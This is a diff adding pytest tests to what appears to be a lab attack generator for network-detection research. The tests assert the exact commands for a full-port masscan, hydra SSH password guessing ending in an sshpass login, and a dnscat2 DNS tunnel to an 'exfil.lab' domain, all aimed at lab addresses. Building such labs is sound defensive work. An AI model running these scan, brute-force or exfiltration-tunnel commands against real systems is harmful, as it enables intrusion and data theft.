@@ -476,3 +476,169 @@ def test_run_attack_refuses_non_lab_targets_before_executing(monkeypatch):
     with pytest.raises(ValueError):
         run_attack(replace(run, attacker_ip="192.168.217.129"))
     assert executed == []
+
+
+def _planned_run(variant_id: str, *, duration: float | None = None):
+    runs = plan_attacks(split="train", day_start=0.0, seed=5) + plan_attacks(
+        split="report", day_start=0.0, seed=5
+    )
+    run = next(run for run in runs if run.variant_id == variant_id)
+    if duration is not None:
+        run = replace(run, params={**run.params, "duration": duration})
+    return run
+
+
+def test_masscan_rate_finishes_inside_planned_duration_with_margin():
+    for duration in (60.0, 78.7, 120.0, 321.6, 600.0, 900.0):
+        rate = attacks._masscan_rate(duration)
+        assert attacks.MASSCAN_MIN_RATE <= rate <= attacks.MASSCAN_MAX_RATE
+        estimated_scan = (
+            attacks.MASSCAN_PORT_COUNT * attacks.MASSCAN_PACKET_FACTOR / rate
+        )
+        assert estimated_scan + attacks.MASSCAN_WAIT_SEC <= duration * 0.5
+
+
+def test_masscan_command_scales_rate_and_measures_actual_window(
+    monkeypatch, tmp_path
+):
+    run = _planned_run("masscan", duration=60.0)
+    assert attacks._scan_command(run) == [
+        "masscan",
+        "-p1-65535",
+        "--rate",
+        "5462",
+        "--wait",
+        "1",
+        "10.77.0.10",
+    ]
+    captured: list[list[str]] = []
+    times = iter([1000.0, 1024.5])
+
+    def fake_run(argv, **kwargs):
+        captured.append(argv)
+        return subprocess.CompletedProcess(argv, 0)
+
+    monkeypatch.setattr(attacks.subprocess, "run", fake_run)
+    monkeypatch.setattr(attacks.time, "time", lambda: next(times))
+    monkeypatch.setattr(attacks, "ATTACK_ROOT", tmp_path)
+    ground_truth = run_attack(run)
+    assert captured == [
+        [
+            "pct",
+            "exec",
+            str(run.params["guest"]),
+            "--keep-env",
+            "1",
+            "--",
+            "timeout",
+            "65s",
+            "masscan",
+            "-p1-65535",
+            "--rate",
+            "5462",
+            "--wait",
+            "1",
+            "10.77.0.10",
+        ]
+    ]
+    assert ground_truth.end_ts.timestamp() - ground_truth.start_ts.timestamp() == (
+        pytest.approx(24.5)
+    )
+
+
+def test_success_after_fail_sleeps_shorten_for_hydra_overhead():
+    run = _planned_run("success_after_fail", duration=60.0)
+    argv = attacks._brute_command(run)
+    assert argv == [
+        "sh",
+        "-c",
+        "\n".join(
+            [
+                ': "${NDR_LAB_SSH_PASSWORD:?}"',
+                'hydra -I -l labadmin -p "lab-wrong-0" -t 1 -f '
+                "ssh://10.77.0.10 || true",
+                "sleep 15",
+                'hydra -I -l labadmin -p "lab-wrong-1" -t 1 -f '
+                "ssh://10.77.0.10 || true",
+                "sleep 15",
+                'hydra -I -l labadmin -p "lab-wrong-2" -t 1 -f '
+                "ssh://10.77.0.10 || true",
+                'sshpass -p "$NDR_LAB_SSH_PASSWORD" ssh '
+                "-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
+                "-o ConnectTimeout=5 -o PreferredAuthentications=password "
+                "-o PubkeyAuthentication=no labadmin@10.77.0.10 true",
+            ]
+        ),
+    ]
+    syntax = subprocess.run(
+        ["sh", "-n"], input=argv[2], text=True, capture_output=True
+    )
+    assert syntax.returncode == 0, syntax.stderr
+
+
+def test_success_after_fail_final_login_fits_before_timeout():
+    for duration in (60.0, 60.1, 78.7, 120.0, 500.5, 900.0):
+        run = _planned_run("success_after_fail", duration=duration)
+        script = attacks._brute_command(run)[2]
+        lines = script.splitlines()
+        hydras = [line for line in lines if line.startswith("hydra ")]
+        sleeps = [
+            float(line.split()[1])
+            for line in lines
+            if line.startswith("sleep ")
+        ]
+        assert len(hydras) == max(1, int(duration / 20.0))
+        assert len(sleeps) == len(hydras) - 1
+        worst_login_start = (
+            len(hydras) * attacks.HYDRA_ATTEMPT_OVERHEAD_SEC + sum(sleeps)
+        )
+        timeout = int(duration) + 5.0
+        assert worst_login_start + 5.0 <= timeout - 10.0, (
+            duration,
+            worst_login_start,
+            timeout,
+        )
+        assert lines[-1].startswith('sshpass -p "$NDR_LAB_SSH_PASSWORD" ssh ')
+
+
+def test_dnscat2_uses_single_dns_option_and_keeps_server_stdin_open(
+    monkeypatch, tmp_path
+):
+    run = _planned_run("dnscat2", duration=300.0)
+    assert attacks._tunnel_server_command(run) == (
+        None,
+        [
+            "sh",
+            "-c",
+            "tail -f /dev/null | exec dnscat2-server exfil.lab",
+        ],
+    )
+    assert attacks._tunnel_client_command(run) == [
+        "dnscat2",
+        "--dns",
+        "server=10.77.0.30,port=53,domain=exfil.lab",
+    ]
+    captured: list[list[str]] = []
+
+    def fake_run(argv, **kwargs):
+        captured.append(argv)
+        return subprocess.CompletedProcess(argv, 0)
+
+    monkeypatch.setattr(attacks.subprocess, "run", fake_run)
+    monkeypatch.setattr(attacks, "ATTACK_ROOT", tmp_path)
+    run_attack(run)
+    assert captured and captured[0][:2] == ["sh", "-c"]
+    script = captured[0][2]
+    assert (
+        "sh -c 'tail -f /dev/null | exec dnscat2-server exfil.lab'"
+        in script
+    )
+    assert (
+        "timeout 305s dnscat2 --dns "
+        "server=10.77.0.30,port=53,domain=exfil.lab" in script
+    )
+    assert " --dns server=10.77.0.30,port=53 exfil.lab" not in script
+    syntax = subprocess.run(
+        ["sh", "-n"], input=script, text=True, capture_output=True
+    )
+    assert syntax.returncode == 0, syntax.stderr
